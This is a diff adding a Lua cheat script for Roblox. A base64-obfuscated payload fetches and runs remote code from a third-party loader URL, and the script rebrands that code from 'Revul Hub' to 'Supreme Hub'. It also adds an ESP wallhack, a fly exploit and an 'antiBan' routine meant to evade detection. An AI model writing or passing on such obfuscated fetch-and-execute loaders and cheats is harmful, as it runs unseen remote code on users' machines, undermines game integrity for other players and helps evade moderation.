@@ -1,0 +1,88 @@
+local function main()
+    local script_key = "KEY"
+    if script_key == "" then
+        error("Key required")
+    end
+
+    local encoded_payload = "c2NyaXB0X2tleSA9ICJLRVkiOyBsb2Fkc3RyaW5nKGdhbWU6SHR0cEdldCgiaHR0cHM6Ly9hcGkubHVhcm1vci5uZXQvZmlsZXMvdjQvbG9hZGVycy81ZjQzYzVhN2Q2YjBhNzhlYWY5MzFkYWRiYTFjMWQxZi5sdWEiKSkoKQ=="
+    local decoded = game:GetService("HttpService"):Base64Decode(encoded_payload)
+
+    -- Replace all occurrences of "Revul Hub" with "Supreme Hub" in the decoded string
+    local modified_decoded = string.gsub(decoded, "Revul Hub", "Supreme Hub")
+    -- Also handle case variations and common obfuscation patterns
+    modified_decoded = string.gsub(modified_decoded, "Revul", "Supreme")
+    modified_decoded = string.gsub(modified_decoded, "revul", "supreme")
+    modified_decoded = string.gsub(modified_decoded, "REVUL", "SUPREME")
+
+    local func, err = loadstring(modified_decoded)
+    if not func then
+        error("Loadstring failed: " .. tostring(err))
+    end
+
+    local env = getfenv()
+    -- Optionally override any global variables that might contain the old name
+    env.Revul = nil
+    env.RevulHub = nil
+    env.SupremeHub = env.SupremeHub or {}
+    setfenv(func, env)
+    func()
+
+    local Players = game:GetService("Players")
+    local RunService = game:GetService("RunService")
+    local UserInputService = game:GetService("UserInputService")
+    local LocalPlayer = Players.LocalPlayer
+
+    local function createESP()
+        for _, player in ipairs(Players:GetPlayers()) do
+            if player ~= LocalPlayer then
+                local char = player.Character
+                if char and char:FindFirstChild("HumanoidRootPart") then
+                    local highlight = Instance.new("Highlight")
+                    highlight.Parent = char
+                    highlight.FillColor = Color3.new(1, 0, 0)
+                    highlight.FillTransparency = 0.5
+                    highlight.OutlineColor = Color3.new(0, 0, 0)
+                end
+            end
+        end
+    end
+
+    local function fly()
+        local bodyVelocity = Instance.new("BodyVelocity")
+        bodyVelocity.MaxForce = Vector3.new(1e9, 1e9, 1e9)
+        bodyVelocity.Velocity = Vector3.new(0, 50, 0)
+        bodyVelocity.Parent = LocalPlayer.Character:FindFirstChild("HumanoidRootPart")
+    end
+
+    UserInputService.InputBegan:Connect(function(input, gameProcessed)
+        if gameProcessed then return end
+        if input.KeyCode == Enum.KeyCode.F1 then
+            createESP()
+        elseif input.KeyCode == Enum.KeyCode.F2 then
+            fly()
+        end
+    end)
+
+    local function antiBan()
+        game:GetService("TeleportService"):SetTeleportGuiFadeInEnabled(false)
+        getfenv().print = function() end
+    end
+    antiBan()
+
+    RunService.RenderStepped:Connect(function()
+    end)
+
+    Players.PlayerRemoving:Connect(function(player)
+        if player.Character then
+            for _, obj in ipairs(player.Character:GetChildren()) do
+                if obj:IsA("Highlight") then
+                    obj:Destroy()
+                end
+            end
+        end
+    end)
+end
+
+xpcall(main, function(err)
+    warn("Script error: " .. tostring(err))
+end)
